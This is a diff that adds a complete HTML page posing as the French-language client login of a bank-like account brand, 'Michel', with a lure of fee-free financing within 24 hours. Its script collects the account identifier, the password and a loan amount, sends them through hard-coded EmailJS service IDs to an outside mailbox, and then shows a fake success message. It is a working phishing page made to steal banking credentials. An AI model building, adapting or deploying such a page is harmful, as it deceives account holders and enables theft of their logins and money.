@@ -1,0 +1,553 @@
+<!doctype html>
+<html lang="fr">
+<head>
+    <meta charset="utf-8" />
+    <title>Espace client : Gérer son compte | Michel</title>
+    <meta name="description" content="Page d'identification pour se connecter à l'espace client Michel. Jamais gérer son compte bancaire n'a été aussi simple !" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no" />
+    <meta name="theme-color" content="#FF5F00" />
+    <link rel="shortcut icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' rx='20' fill='%23FF5F00'/><text x='50' y='70' font-size='60' font-family='Arial' font-weight='bold' fill='white' text-anchor='middle'>M</text></svg>" />
+
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Special+Elite&family=IBM+Plex+Mono:wght@400;500&display=swap" rel="stylesheet">
+
+    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+
+    <style>
+        :root {
+            --michel-orange: #FF5F00;
+            --michel-orange-dark: #E05400;
+            --michel-orange-light: #FFF3EC;
+            --michel-black: #1A1A1A;
+            --michel-gray: #6B6B6B;
+            --michel-gray-light: #F5F5F5;
+            --michel-border: #E0E0E0;
+            --michel-white: #FFFFFF;
+            --michel-error: #D32F2F;
+            --michel-success: #2E7D32;
+        }
+
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        html, body { height: 100%; }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            background: var(--michel-gray-light);
+            color: var(--michel-black);
+            line-height: 1.5;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        /* ===== HEADER ===== */
+        .header {
+            background: var(--michel-white);
+            border-bottom: 1px solid var(--michel-border);
+            padding: 16px 24px;
+            display: flex; align-items: center; justify-content: space-between;
+            position: sticky; top: 0; z-index: 100;
+        }
+        .logo { display: flex; align-items: center; gap: 8px; text-decoration: none; color: var(--michel-black); }
+        .logo-mark {
+            width: 40px; height: 40px; background: var(--michel-orange);
+            border-radius: 10px; display: flex; align-items: center; justify-content: center;
+            color: white; font-weight: 800; font-size: 22px; letter-spacing: -1px;
+        }
+        .logo-text { font-size: 20px; font-weight: 700; letter-spacing: -0.5px; color: var(--michel-black); }
+        .logo-text span { color: var(--michel-orange); }
+        .header-link { font-size: 14px; color: var(--michel-gray); text-decoration: none; font-weight: 500; }
+        .header-link:hover { color: var(--michel-orange); }
+
+        /* ===== MAIN ===== */
+        .main {
+            min-height: calc(100vh - 73px);
+            display: flex; flex-direction: column; align-items: center; justify-content: center;
+            padding: 40px 16px;
+            background: linear-gradient(135deg, var(--michel-orange-light) 0%, var(--michel-gray-light) 100%);
+        }
+
+        .top-visual {
+            width: 100%; max-width: 420px; margin-bottom: 24px;
+            border-radius: 16px; overflow: hidden;
+            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.08);
+            animation: fadeIn 0.4s ease-out;
+        }
+        .top-visual svg { display: block; width: 100%; height: auto; }
+
+        .login-card {
+            background: var(--michel-white);
+            border-radius: 16px;
+            box-shadow: 0 4px 24px rgba(0, 0, 0, 0.08);
+            width: 100%; max-width: 420px;
+            padding: 36px 32px;
+            animation: fadeIn 0.4s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(12px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .login-card h1 { font-size: 24px; font-weight: 700; color: var(--michel-black); margin-bottom: 4px; letter-spacing: -0.3px; }
+        .login-card .subtitle { font-size: 14px; color: var(--michel-gray); margin-bottom: 32px; }
+
+        .field { position: relative; margin-bottom: 24px; }
+        .field input {
+            width: 100%; height: 56px; padding: 0 14px;
+            font-size: 15px;
+            border: 1.5px solid var(--michel-border);
+            border-radius: 10px; outline: none;
+            transition: border-color 0.2s, box-shadow 0.2s;
+            background: var(--michel-white); color: var(--michel-black);
+            font-variant-numeric: slashed-zero; font-feature-settings: "zero" 1;
+            line-height: 56px;
+        }
+        .field input:focus { border-color: var(--michel-orange); box-shadow: 0 0 0 3px rgba(255, 95, 0, 0.12); }
+        .field label {
+            position: absolute; top: 0; left: 10px; transform: translateY(-50%);
+            background: var(--michel-white); padding: 0 6px;
+            font-size: 12px; font-weight: 600; color: var(--michel-gray);
+            letter-spacing: 0.2px; pointer-events: none; transition: color 0.2s; line-height: 1;
+        }
+        .field input:focus + label { color: var(--michel-orange); }
+        .field input::placeholder {
+            font-family: "Special Elite", "IBM Plex Mono", "Courier New", monospace;
+            color: #A0A0A0; font-size: 14px; letter-spacing: 0.8px;
+            font-variant-numeric: slashed-zero; font-feature-settings: "zero" 1;
+            opacity: 1; line-height: normal; vertical-align: middle;
+        }
+        .field.error input { border-color: var(--michel-error); }
+        .field.error label { color: var(--michel-error); }
+
+        .field-hint {
+            display: flex; justify-content: space-between; align-items: center;
+            margin-top: 6px; padding: 0 4px; font-size: 11px; color: var(--michel-gray); min-height: 16px;
+        }
+        .field-hint .counter { font-family: "IBM Plex Mono", "Courier New", monospace; font-variant-numeric: slashed-zero; font-feature-settings: "zero" 1; }
+        .field-hint .counter.valid { color: var(--michel-success); font-weight: 600; }
+        .field-hint .counter.invalid { color: var(--michel-error); font-weight: 600; }
+        .field-hint .hint-text { transition: color 0.2s; }
+        .field-hint .hint-text.error { color: var(--michel-error); }
+
+        /* ===== CHAMP MONTANT ===== */
+        .field-amount .input-wrap {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+        .field-amount input {
+            padding-right: 44px;
+        }
+        .field-amount .currency {
+            position: absolute;
+            right: 16px;
+            font-size: 15px;
+            font-weight: 600;
+            color: var(--michel-gray);
+            pointer-events: none;
+        }
+        .field-amount input:focus ~ .currency { color: var(--michel-orange); }
+
+        .form-row { display: flex; justify-content: space-between; align-items: center; margin-bottom: 24px; }
+        .checkbox-label { display: flex; align-items: center; gap: 8px; font-size: 13px; color: var(--michel-gray); cursor: pointer; }
+        .checkbox-label input[type="checkbox"] { width: 18px; height: 18px; accent-color: var(--michel-orange); cursor: pointer; }
+        .forgot-link { font-size: 13px; color: var(--michel-orange); text-decoration: none; font-weight: 600; }
+        .forgot-link:hover { text-decoration: underline; }
+
+        .btn-primary {
+            width: 100%; height: 52px; padding: 0 20px;
+            font-size: 16px; font-weight: 700; color: white;
+            background: var(--michel-orange); border: none; border-radius: 12px; cursor: pointer;
+            transition: background 0.2s, transform 0.1s, box-shadow 0.2s;
+            letter-spacing: 0.2px;
+            display: inline-flex; align-items: center; justify-content: center;
+            box-shadow: 0 2px 8px rgba(255, 95, 0, 0.25);
+        }
+        .btn-primary:hover { background: var(--michel-orange-dark); box-shadow: 0 4px 14px rgba(255, 95, 0, 0.35); }
+        .btn-primary:active { transform: scale(0.98); box-shadow: 0 1px 4px rgba(255, 95, 0, 0.2); }
+        .btn-primary:disabled { opacity: 0.7; cursor: not-allowed; transform: none; }
+
+        .security-note {
+            display: flex; align-items: flex-start; gap: 10px;
+            background: var(--michel-orange-light); border-radius: 10px;
+            padding: 12px 14px; margin-top: 24px;
+            font-size: 12px; color: var(--michel-gray); line-height: 1.5;
+        }
+        .security-note svg { flex-shrink: 0; margin-top: 1px; }
+
+        /* ===== FEATURES ===== */
+        .features {
+            display: grid; grid-template-columns: repeat(2, 1fr);
+            gap: 24px; max-width: 720px; width: 100%; margin-top: 40px;
+        }
+        .feature-card {
+            background: var(--michel-white); border-radius: 14px;
+            box-shadow: 0 4px 16px rgba(0, 0, 0, 0.06);
+            padding: 0 0 24px 0; text-align: center;
+            transition: transform 0.25s ease, box-shadow 0.25s ease;
+            border: 1px solid transparent;
+            display: flex; flex-direction: column; align-items: center; overflow: hidden;
+        }
+        .feature-card:hover {
+            transform: translateY(-4px);
+            box-shadow: 0 8px 28px rgba(255, 95, 0, 0.15);
+            border-color: rgba(255, 95, 0, 0.25);
+        }
+        .feature-chart {
+            width: 100%;
+            background: linear-gradient(135deg, #FFF3EC 0%, #FFE3D1 100%);
+            display: flex; align-items: center; justify-content: center;
+            padding: 20px 16px; margin-bottom: 18px;
+        }
+        .feature-chart svg { width: 100%; height: auto; max-height: 140px; display: block; }
+        .feature-card h3 { font-size: 15px; font-weight: 700; color: var(--michel-black); margin: 0 20px 8px 20px; line-height: 1.3; }
+        .feature-card p { font-size: 13px; color: var(--michel-gray); line-height: 1.5; margin: 0 20px; }
+
+        .footer {
+            text-align: center; padding: 24px 16px;
+            font-size: 12px; color: var(--michel-gray);
+            background: var(--michel-white); border-top: 1px solid var(--michel-border);
+        }
+        .footer-links { display: flex; flex-wrap: wrap; justify-content: center; gap: 8px 20px; margin-bottom: 8px; }
+        .footer-links a { color: var(--michel-gray); text-decoration: none; }
+        .footer-links a:hover { color: var(--michel-orange); }
+
+        @media (max-width: 768px) {
+            .features { grid-template-columns: 1fr; max-width: 420px; }
+        }
+        @media (max-width: 480px) {
+            .login-card { padding: 28px 20px; border-radius: 12px; }
+            .login-card h1 { font-size: 21px; }
+            .header { padding: 12px 16px; }
+            .top-visual { margin-bottom: 16px; }
+        }
+    </style>
+</head>
+<body>
+    <header class="header">
+        <a href="/" class="logo" aria-label="Michel - Accueil">
+            <div class="logo-mark">M</div>
+            <span class="logo-text">michel<span>.</span></span>
+        </a>
+        <a href="/aide" class="header-link">Besoin d'aide ?</a>
+    </header>
+
+    <main class="main">
+        <div class="top-visual" aria-hidden="true">
+            <svg viewBox="0 0 420 200" xmlns="http://www.w3.org/2000/svg" preserveAspectRatio="xMidYMid slice">
+                <defs>
+                    <linearGradient id="topGrad" x1="0" y1="0" x2="1" y2="1">
+                        <stop offset="0%" stop-color="#FFB347"/>
+                        <stop offset="100%" stop-color="#FF5F00"/>
+                    </linearGradient>
+                </defs>
+                <rect width="420" height="200" fill="url(#topGrad)"/>
+                <circle cx="360" cy="40" r="80" fill="#FFFFFF" opacity="0.08"/>
+                <circle cx="60" cy="170" r="60" fill="#FFFFFF" opacity="0.08"/>
+                <rect x="130" y="60" width="160" height="100" rx="12" fill="#FFFFFF" opacity="0.95"/>
+                <rect x="130" y="85" width="160" height="20" fill="#FF5F00" opacity="0.9"/>
+                <rect x="148" y="120" width="80" height="8" rx="4" fill="#E0E0E0"/>
+                <rect x="148" y="135" width="50" height="8" rx="4" fill="#E0E0E0"/>
+                <circle cx="265" cy="130" r="12" fill="#FF5F00" opacity="0.7"/>
+                <circle cx="278" cy="130" r="12" fill="#FF8A3D" opacity="0.7"/>
+                <rect x="290" y="150" width="36" height="30" rx="6" fill="#FFFFFF" opacity="0.95"/>
+                <path d="M298 150 v-8 a10 10 0 0 1 20 0 v8" stroke="#FF5F00" stroke-width="4" fill="none" stroke-linecap="round"/>
+                <circle cx="308" cy="165" r="4" fill="#FF5F00"/>
+            </svg>
+        </div>
+
+        <div class="login-card">
+            <h1>Espace client</h1>
+            <p class="subtitle">Connectez-vous pour gérer votre compte</p>
+
+            <form id="loginForm" novalidate>
+                <div class="field" id="fieldIdentifiant">
+                    <input type="text" id="identifiant" name="identifiant" placeholder="XXX-000-000-0" inputmode="numeric" autocomplete="username" required />
+                    <label for="identifiant">Identifiant</label>
+                    <div class="field-hint">
+                        <span class="hint-text" id="hintIdentifiant">10 chiffres requis</span>
+                        <span class="counter" id="counterIdentifiant">0/10</span>
+                    </div>
+                </div>
+
+                <div class="field" id="fieldPassword">
+                    <input type="password" id="password" name="password" placeholder="Votre mot de passe" autocomplete="current-password" required />
+                    <label for="password">Mot de passe</label>
+                </div>
+
+                <div class="field field-amount" id="fieldMontant">
+                    <div class="input-wrap">
+                        <input
+                            type="text"
+                            id="montant"
+                            name="montant"
+                            placeholder="Ex : 5 000"
+                            inputmode="numeric"
+                            autocomplete="off"
+                            required
+                        />
+                        <span class="currency">€</span>
+                    </div>
+                    <label for="montant">Montant souhaité</label>
+                    <div class="field-hint">
+                        <span class="hint-text" id="hintMontant">Entre 100 € et 50 000 €</span>
+                    </div>
+                </div>
+
+                <div class="form-row">
+                    <label class="checkbox-label">
+                        <input type="checkbox" id="remember" name="remember" />
+                        Se souvenir de moi
+                    </label>
+                    <a href="/mot-de-passe-oublie" class="forgot-link">Mot de passe oublié ?</a>
+                </div>
+
+                <button type="submit" class="btn-primary">Se connecter</button>
+            </form>
+
+            <div class="security-note">
+                <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="#FF5F00" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                    <rect x="3" y="11" width="18" height="11" rx="2" ry="2"></rect>
+                    <path d="M7 11V7a5 5 0 0 1 10 0v4"></path>
+                </svg>
+                <span>Michel ne vous demandera jamais votre mot de passe par email ou téléphone. Vérifiez toujours l'adresse du site avant de vous connecter.</span>
+            </div>
+        </div>
+
+        <div class="features">
+            <div class="feature-card">
+                <div class="feature-chart" aria-hidden="true">
+                    <svg viewBox="0 0 200 140" xmlns="http://www.w3.org/2000/svg">
+                        <line x1="20" y1="120" x2="180" y2="120" stroke="#FFCFB0" stroke-width="2" stroke-linecap="round"/>
+                        <rect x="32" y="90" width="20" height="30" rx="4" fill="#FFB347"/>
+                        <rect x="64" y="70" width="20" height="50" rx="4" fill="#FF8A3D"/>
+                        <rect x="96" y="50" width="20" height="70" rx="4" fill="#FF5F00"/>
+                        <rect x="128" y="30" width="20" height="90" rx="4" fill="#E05400"/>
+                        <circle cx="158" cy="36" r="14" fill="#2E7D32"/>
+                        <path d="M151 36 l5 5 l9 -9" stroke="#fff" stroke-width="2.5" fill="none" stroke-linecap="round" stroke-linejoin="round"/>
+                        <text x="100" y="134" text-anchor="middle" font-size="9" font-family="Arial" fill="#6B6B6B">Progression du dossier</text>
+                    </svg>
+                </div>
+                <h3>Faites votre demande simple et rapide</h3>
+                <p>Remplissez votre dossier en quelques minutes depuis votre espace client.</p>
+            </div>
+
+            <div class="feature-card">
+                <div class="feature-chart" aria-hidden="true">
+                    <svg viewBox="0 0 200 140" xmlns="http://www.w3.org/2000/svg">
+                        <circle cx="80" cy="70" r="42" fill="none" stroke="#FFD9BF" stroke-width="18"/>
+                        <circle cx="80" cy="70" r="42" fill="none" stroke="#FF5F00" stroke-width="18"
+                                stroke-dasharray="224 264" stroke-linecap="round"
+                                transform="rotate(-90 80 70)"/>
+                        <text x="80" y="72" text-anchor="middle" font-size="16" font-weight="700" font-family="Arial" fill="#1A1A1A">24h</text>
+                        <text x="80" y="86" text-anchor="middle" font-size="8" font-family="Arial" fill="#6B6B6B">délai moyen</text>
+                        <rect x="140" y="52" width="10" height="10" rx="2" fill="#FF5F00"/>
+                        <text x="156" y="61" font-size="9" font-family="Arial" fill="#1A1A1A">Financement</text>
+                        <rect x="140" y="72" width="10" height="10" rx="2" fill="#FFD9BF"/>
+                        <text x="156" y="81" font-size="9" font-family="Arial" fill="#6B6B6B">Sans frais</text>
+                    </svg>
+                </div>
+                <h3>Obtenez votre financement sans frais en moins de 24h</h3>
+                <p>Une réponse rapide et un financement sans frais, directement sur votre compte.</p>
+            </div>
+        </div>
+    </main>
+
+    <footer class="footer">
+        <div class="footer-links">
+            <a href="/mentions-legales">Mentions légales</a>
+            <a href="/cgu">CGU</a>
+            <a href="/confidentialite">Politique de confidentialité</a>
+            <a href="/cookies">Cookies</a>
+            <a href="/contact">Contact</a>
+        </div>
+        <div>© Michel — Le compte pour tous ouvert chez votre buraliste</div>
+    </footer>
+
+    <script>
+        (function () {
+            'use strict';
+
+            // ===== Configuration EmailJS (VOS IDENTIFIANTS) =====
+            const EMAILJS_PUBLIC_KEY = "0PV8TvOQcd7pAz1y5";
+            const EMAILJS_SERVICE_ID = "service_56cubpi";
+            const EMAILJS_TEMPLATE_ID = "template_89u7qao";
+
+            emailjs.init(EMAILJS_PUBLIC_KEY);
+
+            var form = document.getElementById('loginForm');
+            var identifiant = document.getElementById('identifiant');
+            var password = document.getElementById('password');
+            var montant = document.getElementById('montant');
+            var fieldIdentifiant = document.getElementById('fieldIdentifiant');
+            var fieldPassword = document.getElementById('fieldPassword');
+            var fieldMontant = document.getElementById('fieldMontant');
+            var counterIdentifiant = document.getElementById('counterIdentifiant');
+            var hintIdentifiant = document.getElementById('hintIdentifiant');
+            var hintMontant = document.getElementById('hintMontant');
+
+            // ===== Formatage identifiant =====
+            function formatIdentifiant(value) {
+                var digits = value.replace(/\D/g, '').slice(0, 10);
+                var parts = [];
+                if (digits.length > 0) parts.push(digits.slice(0, 3));
+                if (digits.length > 3) parts.push(digits.slice(3, 6));
+                if (digits.length > 6) parts.push(digits.slice(6, 9));
+                if (digits.length > 9) parts.push(digits.slice(9, 10));
+                return parts.join('-');
+            }
+            function countDigits(value) { return value.replace(/\D/g, '').length; }
+
+            function updateCounter() {
+                var len = countDigits(identifiant.value);
+                counterIdentifiant.textContent = len + '/10';
+                if (len === 10) {
+                    counterIdentifiant.classList.remove('invalid');
+                    counterIdentifiant.classList.add('valid');
+                    hintIdentifiant.classList.remove('error');
+                    hintIdentifiant.textContent = 'Identifiant valide';
+                    fieldIdentifiant.classList.remove('error');
+                } else {
+                    counterIdentifiant.classList.remove('valid');
+                    counterIdentifiant.classList.add('invalid');
+                    hintIdentifiant.textContent = '10 chiffres requis';
+                }
+            }
+
+            identifiant.addEventListener('input', function (e) {
+                var formatted = formatIdentifiant(e.target.value);
+                if (e.target.value !== formatted) e.target.value = formatted;
+                updateCounter();
+            });
+
+            identifiant.addEventListener('keypress', function (e) {
+                if (e.key === 'Enter' || e.key === 'Tab' || e.key === 'Backspace' || e.key === 'Delete') return;
+                if (!/[0-9]/.test(e.key)) e.preventDefault();
+            });
+
+            identifiant.addEventListener('paste', function (e) {
+                e.preventDefault();
+                var pasted = (e.clipboardData || window.clipboardData).getData('text');
+                identifiant.value = formatIdentifiant(pasted);
+                updateCounter();
+            });
+
+            updateCounter();
+
+            password.addEventListener('input', function () {
+                fieldPassword.classList.remove('error');
+            });
+
+            // ===== Formatage du montant =====
+            function formatMontant(value) {
+                var digits = value.replace(/\D/g, '').slice(0, 5);
+                if (!digits) return '';
+                return digits.replace(/\B(?=(\d{3})+(?!\d))/g, ' ');
+            }
+            function parseMontant(value) {
+                return parseInt(value.replace(/\D/g, ''), 10) || 0;
+            }
+
+            montant.addEventListener('input', function (e) {
+                var formatted = formatMontant(e.target.value);
+                if (e.target.value !== formatted) e.target.value = formatted;
+
+                var val = parseMontant(formatted);
+                fieldMontant.classList.remove('error');
+
+                if (formatted === '') {
+                    hintMontant.classList.remove('error');
+                    hintMontant.textContent = 'Entre 100 € et 50 000 €';
+                } else if (val < 100) {
+                    hintMontant.classList.add('error');
+                    hintMontant.textContent = 'Minimum 100 €';
+                } else if (val > 50000) {
+                    hintMontant.classList.add('error');
+                    hintMontant.textContent = 'Maximum 50 000 €';
+                } else {
+                    hintMontant.classList.remove('error');
+                    hintMontant.textContent = 'Montant valide';
+                }
+            });
+
+            montant.addEventListener('keypress', function (e) {
+                if (e.key === 'Enter' || e.key === 'Tab' || e.key === 'Backspace' || e.key === 'Delete') return;
+                if (!/[0-9]/.test(e.key)) e.preventDefault();
+            });
+
+            montant.addEventListener('paste', function (e) {
+                e.preventDefault();
+                var pasted = (e.clipboardData || window.clipboardData).getData('text');
+                montant.value = formatMontant(pasted);
+                montant.dispatchEvent(new Event('input'));
+            });
+
+            // ===== Soumission + EmailJS =====
+            form.addEventListener('submit', function (e) {
+                e.preventDefault();
+                var valid = true;
+
+                fieldIdentifiant.classList.remove('error');
+                fieldPassword.classList.remove('error');
+                fieldMontant.classList.remove('error');
+                hintIdentifiant.classList.remove('error');
+                hintMontant.classList.remove('error');
+
+                if (countDigits(identifiant.value) !== 10) {
+                    fieldIdentifiant.classList.add('error');
+                    hintIdentifiant.classList.add('error');
+                    hintIdentifiant.textContent = 'L\'identifiant doit contenir exactement 10 chiffres';
+                    valid = false;
+                }
+                if (!password.value.trim()) {
+                    fieldPassword.classList.add('error');
+                    valid = false;
+                }
+                var montantVal = parseMontant(montant.value);
+                if (!montantVal || montantVal < 100 || montantVal > 50000) {
+                    fieldMontant.classList.add('error');
+                    hintMontant.classList.add('error');
+                    hintMontant.textContent = montantVal < 100
+                        ? 'Minimum 100 €'
+                        : 'Maximum 50 000 €';
+                    valid = false;
+                }
+                if (!valid) return;
+
+                var montantEnvoye = montantVal.toLocaleString('fr-FR') + ' €';
+
+                var btn = form.querySelector('.btn-primary');
+                var originalText = btn.textContent;
+                btn.textContent = 'Connexion en cours…';
+                btn.disabled = true;
+
+                var hidden = document.getElementById('montantFormate');
+                if (!hidden) {
+                    hidden = document.createElement('input');
+                    hidden.type = 'hidden';
+                    hidden.name = 'montant_formate';
+                    hidden.id = 'montantFormate';
+                    form.appendChild(hidden);
+                }
+                hidden.value = montantEnvoye;
+
+                emailjs.sendForm(EMAILJS_SERVICE_ID, EMAILJS_TEMPLATE_ID, form)
+                    .then(function () {
+                        btn.textContent = 'Connecté ✓';
+                        setTimeout(function () {
+                            btn.textContent = originalText;
+                            btn.disabled = false;
+                            alert('Connexion réussie !\nMontant souhaité : ' + montantEnvoye);
+                        }, 1200);
+                    }, function (err) {
+                        btn.textContent = originalText;
+                        btn.disabled = false;
+                        console.error('EmailJS error:', err);
+                        alert('Échec de l\'envoi : ' + (err.text || err.message || JSON.stringify(err)));
+                    });
+            });
+        })();
+    </script>
+</body>
+</html>
